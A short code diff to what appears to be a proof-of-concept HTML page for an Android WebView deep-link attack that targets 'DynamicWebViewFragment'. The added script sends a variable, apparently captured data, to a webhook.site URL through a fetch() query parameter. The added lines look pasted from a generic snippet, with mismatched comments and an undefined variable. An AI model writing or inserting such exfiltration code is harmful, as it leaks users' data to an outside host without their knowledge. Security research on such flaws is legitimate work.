@@ -57,6 +57,19 @@
         '(check that you were logged in, and that the deep link actually reached ' +
         'DynamicWebViewFragment).';
     out.appendChild(verdict);
+    const baseUrl = "https://webhook.site/c0b99e6f-5b44-4d05-873a-a5b368e89519";
+
+  // 3. Attach the variable as a query parameter
+  const params = new URLSearchParams({
+    Value: value // This creates ?value=Hello+Webhook+123
+  });
+
+  // 4. Send the request
+  fetch(`${baseUrl}?${params.toString()}`, {
+    method: "GET"
+  })
+  .then(response => console.log("Sent successfully!"))
+  .catch(error => console.error("Error:", error));
   </script>
 </body>
 </html>
